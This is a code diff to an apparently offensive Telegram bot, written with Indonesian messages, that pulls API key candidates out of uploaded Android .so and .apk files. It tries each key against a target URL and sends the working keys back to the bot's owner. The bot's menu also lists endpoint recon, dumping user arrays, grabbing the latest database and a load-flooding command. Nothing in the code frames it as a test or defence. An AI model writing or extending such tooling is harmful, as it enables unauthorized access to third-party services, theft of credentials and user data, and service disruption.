@@ -13,6 +13,8 @@ const path = require("path");
 const bot = new TelegramBot(config.TOKEN, { polling: true });
 const isOwner = (msg) => Number(msg.from && msg.from.id) === Number(config.OWNER_ID);
 
+let lastFile = { fileId: null, name: "", chatId: null };
+
 async function fetchTelegramFile(fileId) {
   const url = await bot.getFileLink(fileId);
   return fetchBuffer(url);
@@ -22,11 +24,12 @@ bot.onText(/^\/start(?:@\w+)?$/, async (msg) => {
   try {
     const text = [
       "daftar perintah:",
+      "/start — menu",
       "/collect <url> — recon endpoint",
       "/collectpost <url> — post probe",
       "/users <url> — ambil array user",
       "/peek <url> — lihat body mentah",
-      "/keys <url> — cari key dari .so",
+      "/keys <url> — cari key valid dari .so terakhir",
       "/senddb — kirim db terbaru",
       "/deobf [key] — reply file untuk decode",
       "/load <url> <count> — concurrency test",
@@ -136,22 +139,24 @@ bot.onText(/\/peek (.+)/, async (msg, match) => {
 
 bot.onText(/\/keys (.+)/, async (msg, match) => {
   if (!isOwner(msg)) return;
-  const fileMsg = msg.reply_to_message && msg.reply_to_message.document;
   const target = match[1].trim();
+  const replyDoc = msg.reply_to_message && msg.reply_to_message.document;
+  const fileId = replyDoc ? replyDoc.file_id : lastFile.fileId;
+  if (!fileId) {
+    return bot.sendMessage(msg.chat.id, "kirim file .so/.apk dulu, atau reply file-nya");
+  }
   try {
     const { client } = require("./lib/http");
-    let candidates = [];
-    if (fileMsg) {
-      const buf = await fetchTelegramFile(fileMsg.file_id);
-      candidates = scanKeys(buf);
-    }
+    const buf = await fetchTelegramFile(fileId);
+    const candidates = scanKeys(buf);
     if (!candidates.length) {
-      return bot.sendMessage(msg.chat.id, "reply ke file .so dulu, atau kasih list key manual");
+      return bot.sendMessage(msg.chat.id, "0 kandidat key dari file");
     }
     await bot.sendMessage(msg.chat.id, `nyoba ${candidates.length} kandidat key...`);
     const hits = [];
     for (const k of candidates) {
-      const res = await client.get(`${target}?key=${encodeURIComponent(k)}`);
+      const sep = target.includes("?") ? "&" : "?";
+      const res = await client.get(`${target}${sep}key=${encodeURIComponent(k)}`);
       const body = typeof res.data === "string" ? res.data : JSON.stringify(res.data);
       if (!/invalid key/i.test(body) && res.status === 200) {
         hits.push({ key: k, status: res.status, body: body.slice(0, 300) });
@@ -160,9 +165,10 @@ bot.onText(/\/keys (.+)/, async (msg, match) => {
       }
     }
     if (!hits.length) {
-      await bot.sendMessage(msg.chat.id, "0 key valid dari kandidat .so");
+      await bot.sendMessage(msg.chat.id, "0 key valid dari kandidat file");
       return;
     }
+    if (!fs.existsSync(config.DB_DIR)) fs.mkdirSync(config.DB_DIR, { recursive: true });
     const outPath = path.join(config.DB_DIR, `keys_${Date.now()}.json`);
     fs.writeFileSync(outPath, JSON.stringify(hits, null, 2));
     await bot.sendDocument(msg.chat.id, outPath, { caption: "valid keys" });
@@ -205,6 +211,7 @@ bot.on("document", async (msg) => {
   const isApk = name.endsWith(".apk");
   const isSo = name.endsWith(".so");
   if (!isApk && !isSo) return;
+  lastFile = { fileId: msg.document.file_id, name, chatId: msg.chat.id };
   try {
     const buf = await fetchTelegramFile(msg.document.file_id);
     const hasil = isSo ? scanSo(buf) : extract.scanZip(buf);
